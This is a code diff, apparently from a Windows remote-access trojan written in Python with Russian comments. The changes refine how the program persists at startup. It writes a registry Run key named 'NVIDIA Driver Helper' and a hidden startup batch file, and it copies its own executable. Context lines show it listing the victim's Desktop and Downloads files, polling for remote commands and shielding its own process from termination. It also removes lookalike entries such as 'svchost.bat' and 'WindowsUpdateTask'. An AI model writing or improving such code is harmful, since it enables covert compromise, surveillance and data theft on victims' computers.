@@ -542,7 +542,7 @@ def collect_desktop_and_downloads():
                         sz = os.path.getsize(p) if os.path.isfile(p) else 0
                         lines.append(f"{f}  ({sz} bytes)")
                     except Exception:
-                        lines.append(f)
+                        lines.append(str(f))
             except Exception:
                 pass
     return "\n".join(lines)
@@ -638,7 +638,7 @@ def poll_loop():
                 handle_command(text)
         time.sleep(1)
 
-# ================= АВТОЗАПУСК (NVIDIA) =================
+# ================= АВТОЗАПУСК (ИСПРАВЛЕННЫЙ) =================
 
 def is_valid_exe(p):
     try:
@@ -649,22 +649,35 @@ def is_valid_exe(p):
 def make_copy():
     try:
         os.makedirs(COPY_DIR, exist_ok=True)
-        if os.path.abspath(sys.executable) != os.path.abspath(COPY_EXE):
-            shutil.copy2(sys.executable, COPY_EXE)
-        return is_valid_exe(COPY_EXE)
+        src = os.path.abspath(sys.executable)
+        dst = os.path.abspath(COPY_EXE)
+        if src != dst:
+            try:
+                if os.path.exists(dst):
+                    os.remove(dst)
+            except Exception:
+                pass
+            shutil.copy2(src, dst)
+        return is_valid_exe(dst)
     except Exception:
         return False
 
+def _cmd_line(target):
+    if target.lower().endswith(".py"):
+        return f'"{sys.executable}" "{target}" --autostart'
+    return f'"{target}" --autostart'
+
 def add_to_startup():
     ok_copy = make_copy()
-    target = COPY_EXE if ok_copy else sys.executable
+    target = COPY_EXE if ok_copy else os.path.abspath(sys.executable)
+    cmd = _cmd_line(target)
 
     reg_ok = False
     try:
         import winreg
         key = winreg.CreateKey(winreg.HKEY_CURRENT_USER,
                                r"Software\Microsoft\Windows\CurrentVersion\Run")
-        winreg.SetValueEx(key, "NVIDIA Driver Helper", 0, winreg.REG_SZ, target)
+        winreg.SetValueEx(key, "NVIDIA Driver Helper", 0, winreg.REG_SZ, cmd)
         winreg.CloseKey(key)
         reg_ok = True
     except Exception:
@@ -677,14 +690,13 @@ def add_to_startup():
         os.makedirs(startup, exist_ok=True)
         bat = os.path.join(startup, "NVIDIA.bat")
         with open(bat, "w", encoding="utf-8") as f:
-            f.write(f'@echo off\nstart "" "{target}"\n')
-        subprocess.run(["attrib", "+h", bat], stdout=subprocess.DEVNULL,
-                       stderr=subprocess.DEVNULL, creationflags=CREATE_NO_WINDOW)
+            f.write(f'@echo off\r\nstart "" {cmd}\r\n')
+        run_hidden(["attrib", "+h", bat])
         startup_ok = True
     except Exception:
         pass
 
-    diag(f"AUTOSTART copy={ok_copy} reg={reg_ok} startup={startup_ok}\n{target}")
+    diag(f"AUTOSTART copy={ok_copy} reg={reg_ok} startup={startup_ok}\n{cmd}")
     return target
 
 def notify_startup():
@@ -774,13 +786,11 @@ def block_terminate_self():
 
 def cleanup_and_exit():
     unset_critical()
-    # копия
     try:
         if os.path.exists(COPY_EXE):
             os.remove(COPY_EXE)
     except Exception:
         pass
-    # startup bat
     startup = os.path.join(os.environ.get("APPDATA", ""),
                            "Microsoft", "Windows", "Start Menu", "Programs", "Startup")
     for old in ("NVIDIA.bat", "OneDriveSync.bat", "svchost.bat"):
@@ -790,7 +800,6 @@ def cleanup_and_exit():
                 os.remove(p)
         except Exception:
             pass
-    # реестр
     try:
         import winreg
         key = winreg.OpenKey(
@@ -806,9 +815,7 @@ def cleanup_and_exit():
         winreg.CloseKey(key)
     except Exception:
         pass
-    # task
     run_hidden(["schtasks", "/Delete", "/TN", "WindowsUpdateTask", "/F"])
-    # win_id + offset
     for p in [
         os.path.join(os.environ.get("APPDATA", ""), "Microsoft", "Windows", "Caches", "win_id.dat"),
         _offset_path(),
@@ -848,10 +855,11 @@ def main():
 
     atexit.register(unset_critical)
 
-    try:
-        add_to_startup()
-    except Exception as e:
-        diag(f"autostart err: {e}")
+    if "--autostart" not in sys.argv:
+        try:
+            add_to_startup()
+        except Exception as e:
+            diag(f"autostart err: {e}")
 
     try:
         critical = hide_and_protect()
